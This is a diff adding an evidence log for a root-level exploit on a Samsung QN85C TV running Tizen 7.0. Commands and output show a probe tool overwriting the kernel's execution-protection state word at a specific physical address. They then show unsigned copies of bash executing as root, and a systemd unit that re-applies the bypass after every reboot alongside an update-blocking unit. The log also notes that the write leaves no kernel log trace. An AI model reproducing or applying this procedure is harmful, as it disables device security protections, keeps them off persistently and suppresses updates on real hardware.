@@ -1,0 +1,60 @@
+# Live FDET read + one-shot flip evidence — Samsung QN85C (Tizen 7.0, kernel 5.4.77 armv7l)
+# at <TV_IP>, 2026-12-05. Route: PIN-gated root exec channel -> uid 0 ->
+# /usr/bin/dotnet /tmp/FdetProbe.dll (upstream FdetProbe payload; this repo's
+# poc/UepFlip.cs is a compact reimplementation of the same primitive).
+#
+# 1. One-shot compare-before-write flip of the UEP state word (physical 0x2097371C,
+#    page offset 0x71C of physical page 0x20973000):
+$ /usr/bin/dotnet /tmp/FdetProbe.dll write-words-if 0x2097371C 0 0x1 0x0
+words_before word=0 00000001 00000000 000004e2 0000000a 00000000 00000000 00000000 00000000
+words_before word=8 00000180 c0973740 c0973740 c02a8640 00000122 00000000 000057f2 c0046114
+words_before word=16 3b200000 e4ac8d80 00000004 0000ea60 00000001 00000181 c0973774 c0973774
+words_after word=0 00000000 00000000 000004e2 0000000a 00000000 00000000 00000000 00000000
+words_after word=8 00000180 c0973740 c0973740 c02a8640 00000122 00000000 000057f2 c0046114
+words_after word=16 3b200000 e4ac8d80 00000004 0000ea60 00000001 00000181 c0973774 c0973774
+WRI_RC=0
+
+# 2. Independent read-back (fresh process, page 0x20973000, offsets 0x700-0x75C):
+#    state word at 0x71C reads 0; all seven neighborhood anchors intact.
+$ /usr/bin/dotnet /tmp/FdetProbe.dll read-words 0x20973700 24
+read_words physical=0x20973700 page=0x20973000 offset=0x700 words=24
+words word=0 00000000 00000000 00000000 00000000 c0826364 c0826280 c0862a4c 00000000
+words word=8 00000000 000004e2 0000000a 00000000 00000000 00000000 00000000 00000180
+words word=16 c0973740 c0973740 c02a8640 00000122 00000000 000057f2 c0046114 3b200000
+
+# 3. Exec-wall lift test (the decisive verification): a fresh copy of a signed
+#    system binary, which EPERM'd pre-flip from /tmp, /opt,
+#    /home/owner/share/tmp/sdk_tools and the app bin dir (inode-based, not
+#    path-scoped), now executes as uid 0:
+$ cp /bin/bash /tmp/tsh5 && chmod 755 /tmp/tsh5 && /tmp/tsh5 -c "echo UEP_WALL_LIFTED"; echo EXEC_RC=$?
+UEP_WALL_LIFTED
+EXEC_RC=0
+
+# 4. Service health after the flip (PIN-gated status endpoint, trimmed):
+{"ok":true,"ts":"2026-12-06T02:20:27.338Z","diagnosis":"Everything looks healthy.",
+ "developer":{"mode":true,"source":"root-read"},
+ "sdbd":{"process":true,"port":"open","handshake":"ok","lastArmError":null},
+ "root":{"listening":true,"connected":true,"root":true,"identity":{"uid":0}},
+ "services":{"homebrew":"up"},"memory":{"pressure":"low"},"oom":{"kills":[],"source":"root-dmesg"}}
+
+# Kernel log stayed silent on both sides: dmesg carries no uep/sfd/smack denial
+# pre-flip and no "UEP has been disabled" post-flip (that log fires only on the
+# module's own disable path, which a direct FDET write bypasses).
+
+# 5. Per-boot re-arm verified across a real soft reboot (2026-12-05/06):
+#    unit tv-uep-flip.service (Restart=always, 300 s loop) + script
+#    /opt/etc/tap/uep-flip.sh. Kernel re-arms the word to 1 at boot; the
+#    unit's first flip turns it back to 0; later iterations are idempotent.
+$ systemctl is-active tv-uep-flip tv-ota-block   # exit 0 => both units active
+$ tail -8 /opt/var/tv-uep-flip.log
+[12-05 21:46:30] flip exit 0
+flip page=0x20973000 state=0 already-disabled
+[12-05 21:51:46] uep-flip started (pid 6222)
+flip page=0x20973000 state 1->0 ok
+[12-05 21:51:48] flip exit 0
+flip page=0x20973000 state=0 already-disabled
+$ /usr/bin/dotnet /opt/etc/tap/FdetProbe.dll read-words 0x20973700 24 | head -2
+words word=0 00000000 00000000 00000000 00000000 c0826364 c0826280 c0862a4c 00000000
+$ cp /bin/bash /tmp/tsh6 && chmod 755 /tmp/tsh6 && /tmp/tsh6 -c 'echo WALL_LIFTED_POST_REBOOT'; echo RC=$?; rm -f /tmp/tsh6
+WALL_LIFTED_POST_REBOOT
+RC=0
